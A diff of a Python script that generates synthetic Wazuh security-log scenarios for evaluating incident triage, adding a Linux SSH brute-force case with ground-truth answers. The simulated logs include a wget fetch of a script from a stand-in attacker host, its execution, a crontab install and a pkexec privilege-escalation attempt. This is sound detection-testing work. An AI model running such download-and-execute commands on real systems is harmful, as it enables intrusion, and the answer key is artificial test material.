@@ -1,13 +1,15 @@
-"""Génère les scénarios d'évaluation S1 à S5 (chapitre 14.1).
+"""Génère les scénarios d'évaluation S1 à S6 (chapitre 14.1).
 
 Chaque scénario reproduit, au format exact des documents Wazuh (Sysmon /
-Security via le décodeur windows_eventchannel), ce que produit le rejeu des
+Security via le décodeur windows_eventchannel ; sshd, PAM, sudo et auditd pour le
+scénario Linux S6), ce que produit le rejeu des
 tests Atomic Red Team correspondants dans le laboratoire, avec du bruit de fond
 réaliste. Il contient :
   - alert          l'alerte Wazuh (index wazuh-alerts-*) qui déclenche l'enquête ;
   - logs           les événements bruts (wazuh-archives-*) et les alertes ;
   - misp           les attributs MISP (format /attributes/restSearch) ;
   - threat_intel   les réponses brutes de VirusTotal et AbuseIPDB ;
+  - vulnerabilities l'état des vulnérabilités des hôtes (index wazuh-states-vulnerabilities-*) ;
   - ground_truth   la vérité terrain : verdict, techniques, événements clés, IOC.
 
     python lab/scenarios/build_scenarios.py
@@ -26,6 +28,9 @@ OUT = Path(__file__).resolve().parent
 HOSTS = {
     "WIN10-01": {"id": "001", "ip": "192.168.56.20", "fqdn": "WIN10-01.lab.local"},
     "WIN-SRV01": {"id": "002", "ip": "192.168.56.21", "fqdn": "WIN-SRV01.lab.local"},
+}
+LINUX_HOSTS = {
+    "UBU-SRV01": {"id": "003", "ip": "192.168.56.31", "hostname": "ubu-srv01"},
 }
 SYSMON = "Microsoft-Windows-Sysmon"
 SECURITY = "Microsoft-Windows-Security-Auditing"
@@ -76,6 +81,43 @@ class Builder:
             doc["rule"] = rule
         self.logs.append(doc)
         return doc
+
+    def linux(self, offset_s: float, host: str, program: str, message: str, data: dict, decoder: str,
+              pid: int | None = None, location: str = "/var/log/auth.log", full_log: str | None = None) -> dict:
+        """Événement Linux (syslog / journald / auditd) tel que décodé par Wazuh."""
+        self.n += 1
+        t = self.ts(offset_s)
+        h = LINUX_HOSTS[host]
+        stamp = t.strftime("%b %d %H:%M:%S")
+        doc = {
+            "_id": f"{self.sid}-evt-{self.n:03d}",
+            "timestamp": t.strftime("%Y-%m-%dT%H:%M:%S.") + f"{t.microsecond // 1000:03d}+0000",
+            "agent": {"id": h["id"], "name": host, "ip": h["ip"]},
+            "manager": {"name": "wazuh-siem"},
+            "decoder": {"name": decoder, **({"parent": decoder} if decoder in {"sshd", "pam"} else {})},
+            "predecoder": {"program_name": program, "timestamp": stamp, "hostname": h["hostname"]},
+            "location": location,
+            "full_log": full_log or f"{stamp} {h['hostname']} {program}{f'[{pid}]' if pid else ''}: {message}",
+            "data": data,
+        }
+        self.logs.append(doc)
+        return doc
+
+    def audit_exec(self, offset_s: float, host: str, argv: list[str], exe: str, auid: str, uid: str, pid: int,
+                   ppid: int, session: str) -> dict:
+        t = self.ts(offset_s)
+        serial = 800 + self.n
+        execve = {f"a{i}": a for i, a in enumerate(argv)}
+        full = (f"type=SYSCALL msg=audit({t.timestamp():.3f}:{serial}): arch=c000003e syscall=59 success=yes exit=0 "
+                f"ppid={ppid} pid={pid} auid={auid} uid={uid} gid={uid} euid={uid} ses={session} tty=pts0 "
+                f"comm=\"{exe.rsplit('/', 1)[-1]}\" exe=\"{exe}\" key=\"audit-wazuh-c\" "
+                f"type=EXECVE argc={len(argv)} " + " ".join(f'a{i}="{a}"' for i, a in enumerate(argv)))
+        data = {"audit": {"type": "SYSCALL", "id": str(serial), "syscall": "59", "success": "yes", "exe": exe,
+                          "command": exe.rsplit("/", 1)[-1], "auid": auid, "uid": uid, "euid": uid, "pid": str(pid),
+                          "ppid": str(ppid), "session": session, "tty": "pts0", "key": "audit-wazuh-c",
+                          "execve": execve}}
+        return self.linux(offset_s, host, "auditd", "", data, "auditd", location="/var/log/audit/audit.log",
+                          full_log=full)
 
     def proc(self, offset_s, host, image, cmd, parent_image, parent_cmd, user, key, parent_key, pid, ppid,
              hashes_seed=None, integrity="Medium"):
@@ -399,10 +441,140 @@ def scenario_s5() -> dict:
     }
 
 
+# --------------------------------------------------------------------------- S6
+def vuln_state(host: str, package: str, version: str, ptype: str, cve: str, severity: str, score: float,
+               detected: str, published: str, description: str) -> dict:
+    """Document de l'index wazuh-states-vulnerabilities-* (module de détection des vulnérabilités 4.8+)."""
+    h = LINUX_HOSTS[host]
+    return {
+        "_id": f"{h['id']}_{package}_{cve}",
+        "agent": {"id": h["id"], "name": host, "type": "Wazuh", "version": "v4.14.0"},
+        "host": {"os": {"full": "Ubuntu 20.04.6 LTS (Focal Fossa)", "name": "Ubuntu", "platform": "ubuntu",
+                        "type": "ubuntu", "version": "20.04.6", "kernel": "5.4.0-182-generic"}},
+        "package": {"name": package, "version": version, "type": ptype, "architecture": "amd64"},
+        "vulnerability": {"id": cve, "severity": severity, "score": {"base": score, "version": "3.1"},
+                          "detected_at": detected, "published_at": published, "description": description,
+                          "reference": f"https://nvd.nist.gov/vuln/detail/{cve}", "category": "Packages",
+                          "classification": "CVSS", "enumeration": "CVE", "scanner": {"vendor": "Wazuh"},
+                          "under_evaluation": False},
+        "wazuh": {"cluster": {"name": "wazuh-siem"}, "schema": {"version": "1.0.0"}},
+    }
+
+
+def scenario_s6() -> dict:
+    """Force brute SSH, connexion réussie depuis la même IP, puis activité post-authentification."""
+    b = Builder("S6", datetime(2026, 10, 17, 14, 0, 0, tzinfo=timezone.utc))
+    host, attacker, admin_ws = "UBU-SRV01", "192.0.2.77", "192.168.56.10"
+    url = f"http://{attacker}:8000/x.sh"
+    ssh = lambda off, msg, data, pid: b.linux(off, host, "sshd", msg, data, "sshd", pid=pid)  # noqa: E731
+
+    # Bruit : administration légitime par clé publique, tâches planifiées, mises à jour
+    b.linux(30, host, "sshd", f"Accepted publickey for admin from {admin_ws} port 50122 ssh2: ED25519 SHA256:q2Jf",
+            {"srcip": admin_ws, "srcport": "50122", "dstuser": "admin"}, "sshd", pid=1803)
+    b.linux(31, host, "sshd", "pam_unix(sshd:session): session opened for user admin(uid=1000) by (uid=0)",
+            {"dstuser": "admin", "uid": "1000"}, "pam", pid=1803)
+    b.linux(95, host, "sudo", "", {"srcuser": "admin", "dstuser": "root", "tty": "pts/1", "pwd": "/home/admin",
+                                    "command": "/usr/bin/apt-get update"}, "sudo",
+            full_log=f"Oct 17 14:01:35 ubu-srv01 sudo:    admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; "
+                     f"COMMAND=/usr/bin/apt-get update")
+    b.linux(240, host, "CRON", "(root) CMD (/usr/local/bin/backup.sh)", {"srcuser": "root"}, "cron", pid=1902,
+            location="/var/log/syslog")
+
+    failures: list[dict] = []
+    alerts_fail: list[dict] = []
+    users = ["oracle", "admin", "test", "ubuntu", "postgres", "git", "deploy", "deploy", "deploy", "deploy", "deploy"]
+    for i, user in enumerate(users):
+        off = 300 + i * 7.5
+        port = str(51200 + i)
+        invalid = user in {"oracle", "test", "postgres", "git"}
+        msg = (f"Failed password for invalid user {user} from {attacker} port {port} ssh2" if invalid else
+               f"Failed password for {user} from {attacker} port {port} ssh2")
+        ev = ssh(off, msg, {"srcip": attacker, "srcport": port, "srcuser" if invalid else "dstuser": user}, 2200 + i)
+        failures.append(ev)
+        rid, desc, mitre = (("5710", "sshd: Attempt to login using a non-existent user", ["T1110.001", "T1021.004"])
+                            if invalid else ("5760", "sshd: authentication failed.", ["T1110.001", "T1021.004"]))
+        alerts_fail.append(alert_from(ev, rid, 5, desc, mitre,
+                                      ["syslog", "sshd", "authentication_failed", *(["invalid_login"] if invalid else [])], b))
+    seed = alert_from(failures[9], "5763", 10, "sshd: brute force trying to get access to the system. Authentication failed.",
+                      ["T1110"], ["syslog", "sshd", "authentication_failures"], b)
+
+    ok = ssh(392.4, f"Accepted password for deploy from {attacker} port 51311 ssh2",
+             {"srcip": attacker, "srcport": "51311", "dstuser": "deploy"}, 2290)
+    a_ok = alert_from(ok, "5715", 3, "sshd: authentication success.", ["T1078", "T1021"],
+                      ["syslog", "sshd", "authentication_success"], b)
+    sess = b.linux(392.9, host, "sshd", "pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+                   {"dstuser": "deploy", "uid": "1001"}, "pam", pid=2290)
+    alert_from(sess, "5501", 3, "PAM: Login session opened.", ["T1078"], ["pam", "syslog", "authentication_success"], b)
+
+    c1 = b.audit_exec(431.0, host, ["id"], "/usr/bin/id", "1001", "1001", 2301, 2295, "7")
+    c2 = b.audit_exec(436.5, host, ["uname", "-a"], "/usr/bin/uname", "1001", "1001", 2302, 2295, "7")
+    c3 = b.audit_exec(447.2, host, ["wget", "-q", url, "/tmp/.x.sh"], "/usr/bin/wget", "1001", "1001", 2305, 2295, "7")
+    c3["full_log"] = c3["full_log"].replace(f'a3="/tmp/.x.sh"', 'a3="/tmp/.x.sh"')
+    a_dl = alert_from(c3, "100240", 12, "Téléchargement d'un fichier vers un répertoire temporaire (wget/curl)",
+                      ["T1105"], ["local", "linux", "audit", "download"], b)
+    c4 = b.audit_exec(452.8, host, ["chmod", "+x", "/tmp/.x.sh"], "/usr/bin/chmod", "1001", "1001", 2306, 2295, "7")
+    alert_from(c4, "80792", 3, "Audit: Command: /usr/bin/chmod.", [], ["audit", "audit_command"], b)
+    c5 = b.audit_exec(455.1, host, ["/bin/bash", "/tmp/.x.sh"], "/usr/bin/bash", "1001", "1001", 2308, 2295, "7")
+    alert_from(c5, "80792", 3, "Audit: Command: /usr/bin/bash.", [], ["audit", "audit_command"], b)
+    c6 = b.audit_exec(461.9, host, ["crontab", "/tmp/.c"], "/usr/bin/crontab", "1001", "1001", 2311, 2308, "7")
+    a_cron = alert_from(c6, "100241", 10, "Modification de la crontab d'un utilisateur (persistance possible)",
+                        ["T1053.003"], ["local", "linux", "audit", "persistence"], b)
+    c7 = b.audit_exec(470.4, host, ["pkexec"], "/usr/bin/pkexec", "1001", "0", 2315, 2308, "7")
+    a_pk = alert_from(c7, "100242", 12, "Exécution de pkexec : tentative d'élévation de privilèges possible (CVE-2021-4034)",
+                      ["T1068"], ["local", "linux", "audit", "privilege_escalation"], b)
+    net = b.linux(449.0, host, "kernel", f"[UFW AUDIT] OUT=eth0 SRC=192.168.56.31 DST={attacker} PROTO=TCP SPT=40122 DPT=8000",
+                  {"srcip": "192.168.56.31", "dstip": attacker, "dstport": "8000", "protocol": "TCP"}, "kernel",
+                  location="/var/log/kern.log")
+    b.linux(900, host, "sshd", f"Received disconnect from {attacker} port 51311:11: disconnected by user",
+            {"srcip": attacker, "srcport": "51311"}, "sshd", pid=2290)
+
+    detected = "2026-10-01T03:12:44Z"
+    vulns = [
+        vuln_state(host, "policykit-1", "0.105-26ubuntu1", "deb", "CVE-2021-4034", "High", 7.8, detected,
+                   "2022-01-28T20:15:00Z", "Local privilege escalation in polkit's pkexec (PwnKit)."),
+        vuln_state(host, "sudo", "1.8.31-1ubuntu1", "deb", "CVE-2021-3156", "High", 7.8, detected, "2021-01-26T21:15:00Z",
+                   "Sudo before 1.9.5p2 has a heap-based buffer overflow (Baron Samedit)."),
+        vuln_state(host, "openssh-server", "1:8.2p1-4ubuntu0.5", "deb", "CVE-2023-38408", "Critical", 9.8, detected,
+                   "2023-07-20T03:15:00Z", "The PKCS#11 feature in ssh-agent in OpenSSH before 9.3p2 allows remote code execution."),
+        vuln_state(host, "curl", "7.68.0-1ubuntu2.18", "deb", "CVE-2023-38545", "Critical", 9.8, detected,
+                   "2023-10-18T04:15:00Z", "SOCKS5 heap buffer overflow in curl."),
+        vuln_state(host, "libc6", "2.31-0ubuntu9.9", "deb", "CVE-2023-4911", "High", 7.8, detected, "2023-10-03T18:15:00Z",
+                   "Buffer overflow in the GNU C Library's dynamic loader ld.so (Looney Tunables)."),
+    ]
+    return {
+        "id": "S6",
+        "name": "Force brute SSH, connexion réussie et exécution post-authentification (Linux)",
+        "description": "Un serveur Ubuntu exposé subit une attaque par force brute SSH ; un mot de passe faible du compte "
+                       "deploy est trouvé ; l'attaquant se connecte depuis la même IP, télécharge et exécute un script, "
+                       "installe une tâche cron et tente une élévation de privilèges avec pkexec (CVE-2021-4034).",
+        "atomic_tests": ["T1110.001 (Hydra contre sshd)", "T1078.003", "T1105 (wget vers /tmp)", "T1053.003 (crontab)",
+                         "T1068 (pkexec)"],
+        "alert": seed,
+        "logs": b.logs,
+        "misp": {attacker: [misp_attr(9601, attacker, "ip-src", 1610, "Botnet de force brute SSH (Mirai-like)", 2,
+                                      ["tlp:green", "misp-galaxy:mitre-attack-pattern=\"Brute Force - T1110\""])]},
+        "threat_intel": {attacker: {"virustotal": vt(8, 55, extra={"as_owner": "Example Transit", "country": "DE"}),
+                                    "abuseipdb": abuse(100, 2875, "DE", "Example Transit")}},
+        "vulnerabilities": vulns,
+        "ground_truth": {
+            "verdict": "true_positive",
+            "techniques": ["T1110.001", "T1078", "T1105", "T1053.003"],
+            "acceptable_techniques": ["T1110", "T1021.004", "T1021", "T1059.004", "T1059", "T1068", "T1053",
+                                      "T1078.003", "T1548", "T1548.003", "T1082", "T1033"],
+            "key_events": [failures[0]["_id"], failures[9]["_id"], ok["_id"], sess["_id"], c3["_id"], c5["_id"],
+                           c6["_id"], c7["_id"]],
+            "malicious_iocs": [attacker],
+            "correlation": {"pattern": "ssh_bruteforce_compromise", "user": "deploy", "source_ip": attacker,
+                            "alerts": [seed["_id"], a_ok["_id"], a_dl["_id"], a_cron["_id"], a_pk["_id"]]},
+            "network_event": net["_id"],
+        },
+    }
+
+
 def main() -> None:
     builders = {"S1": (scenario_s1, "encoded_powershell"), "S2": (scenario_s2, "persistence"),
                 "S3": (scenario_s3, "credential_access"), "S4": (scenario_s4, "false_positive_sccm"),
-                "S5": (scenario_s5, "prompt_injection")}
+                "S5": (scenario_s5, "prompt_injection"), "S6": (scenario_s6, "ssh_bruteforce")}
     for sid, (fn, slug) in builders.items():
         scenario = fn()
         path = OUT / f"{sid}_{slug}.json"
